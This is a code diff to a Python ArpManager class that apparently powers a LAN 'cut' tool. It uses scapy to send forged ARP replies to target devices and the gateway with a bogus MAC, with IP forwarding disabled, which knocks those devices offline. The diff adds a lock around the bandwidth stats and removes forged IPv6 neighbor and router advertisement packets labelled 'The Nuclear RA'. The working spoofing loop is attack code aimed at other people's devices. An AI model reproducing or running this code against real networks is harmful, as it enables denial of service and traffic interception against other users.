@@ -129,6 +129,7 @@ class ArpManager:
         self.bandwidth_stats = {} # {ip: {"bytes": 0, "last_kbps": 0, "last_time": time.time()}}
         self.is_running = True
         self.global_state = False # True = Everyone Cut
+        self.bw_lock = threading.Lock()
         self._init_system()
         
         # Start Sniffing Thread (Bandwidth)
@@ -172,17 +173,19 @@ class ArpManager:
                 src = pkt[IP].src
                 dst = pkt[IP].dst
                 size = len(pkt)
-                for ip in [src, dst]:
-                    if ip not in self.bandwidth_stats:
-                        self.bandwidth_stats[ip] = {"bytes": 0, "last_kbps": 0, "last_time": time.time()}
-                    self.bandwidth_stats[ip]["bytes"] += size
+                with self.bw_lock:
+                    for ip in [src, dst]:
+                        if ip not in self.bandwidth_stats:
+                            self.bandwidth_stats[ip] = {"bytes": 0, "last_kbps": 0, "last_time": time.time()}
+                        self.bandwidth_stats[ip]["bytes"] += size
 
         sniff(iface=self.interface, prn=packet_handler, store=0)
 
     def get_bandwidth(self, ip):
-        stats = self.bandwidth_stats.get(ip)
-        if not stats: return 0
-        
+        with self.bw_lock:
+            stats = self.bandwidth_stats.get(ip)
+            if not stats: return 0
+            
         now = time.time()
         elapsed = now - stats["last_time"]
         if elapsed >= 1.0:
@@ -265,24 +268,15 @@ class ArpManager:
 
     def _spoof_loop(self, ip, mac):
         self._toggle_ip_forwarding(enable=False)
-        bogus_mac = "08:00:27:00:00:00" 
+        bogus_mac = "08:00:27:00:00:00"
         
         pkt_target = Ether(dst=mac)/ARP(op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=bogus_mac)
         pkt_gateway = Ether(dst=self.gateway_mac)/ARP(op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=bogus_mac)
         
-        ipv6_gw = "fe80::1"
-        pkt_v6_na = IPv6(dst="ff02::1")/ICMPv6ND_NA(tgt=ipv6_gw, R=1, S=1, O=1)/ICMPv6NDOptDstLLAddr(lladdr=bogus_mac)
-        
-        # RA Attack: Tells device we are the IPv6 Router (High Priority)
-        # We broadcast this to the target to disrupt their RA table
-        pkt_v6_ra = IPv6(dst=mac)/ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=1800, prf='High')/ICMPv6NDOptDstLLAddr(lladdr=bogus_mac)
-
         while self.active_targets.get(ip, {}).get("running", False):
             try:
                 sendp(pkt_target, verbose=False)
                 sendp(pkt_gateway, verbose=False)
-                sendp(pkt_v6_na, verbose=False)
-                sendp(pkt_v6_ra, verbose=False) # The Nuclear RA
                 time.sleep(0.7)
             except:
                 break
@@ -328,6 +322,7 @@ class ArpManager:
             if ip in self.active_targets:
                 self.active_targets[ip]["running"] = False
                 self._restore(ip, mac)
+                del self.active_targets[ip]
 
     def toggle_all(self, state, devices=None):
         self.global_state = state
